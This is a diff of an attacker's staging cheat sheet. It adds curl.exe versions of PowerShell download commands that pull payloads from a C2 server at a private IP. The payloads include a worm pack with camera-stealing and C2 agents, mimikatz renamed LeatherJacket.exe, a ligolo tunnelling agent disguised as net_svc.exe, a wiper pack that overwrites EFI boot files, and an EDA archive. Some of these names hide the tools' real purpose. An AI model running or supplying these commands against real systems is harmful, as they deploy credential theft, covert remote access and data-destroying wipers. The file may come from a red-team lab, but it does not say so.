@@ -1,22 +1,44 @@
 worm pack:
+    iwr: 
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/GO-CRAZY/goCrazyNoisey.exe" -o goCrazyNoisey.exe;
 iwr "http://172.16.50.169:8080/C2-app/PY-er/CAM/EXE-er/camGobblerAgent.exe" -o camGobblerAgent.exe
 iwr "http://172.16.50.169:8080/C2-app/PY-er/C2/EXE-er/silentDemon.exe" -o silentDemon.exe
 
+    curl.exe:
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/GO-CRAZY/goCrazyNoisey.exe" -o goCrazyNoisey.exe;
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PY-er/CAM/EXE-er/camGobblerAgent.exe" -o camGobblerAgent.exe
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PY-er/C2/EXE-er/silentDemon.exe" -o silentDemon.exe
+
+
 mimikatz:
+    iwr:
 iwr "http://172.16.50.169:8080/LeatherJacket.exe" -o LeatherJacket.exe
 
+    curl.exe:
+curl.exe -fL "http://172.16.50.169:8080/LeatherJacket.exe" -o LeatherJacket.exe
+
 ligolo agent:
+    iwr:
 iwr "http://172.16.50.169:8080/net_svc.exe" -o net_svc.exe
+
+    curl.exe:
+curl.exe -fL "http://172.16.50.169:8080/net_svc.exe" -o net_svc.exe
 
 
 whiper pack:
+    iwr:
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/overEFI.ps1" -o overEFI.ps1;
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
+    curl.exe:
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/overEFI.ps1" -o overEFI.ps1;
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
 
 
 EDA:
+    iwr:
 iwr "http://172.16.50.169:8080/C2-app/EDA_huss.zip" -o EDA_huss.zip
+    curl.exe:
+curl -fL "http://172.16.50.169:8080/C2-app/EDA_huss.zip" -o EDA_huss.zip
 
 
 
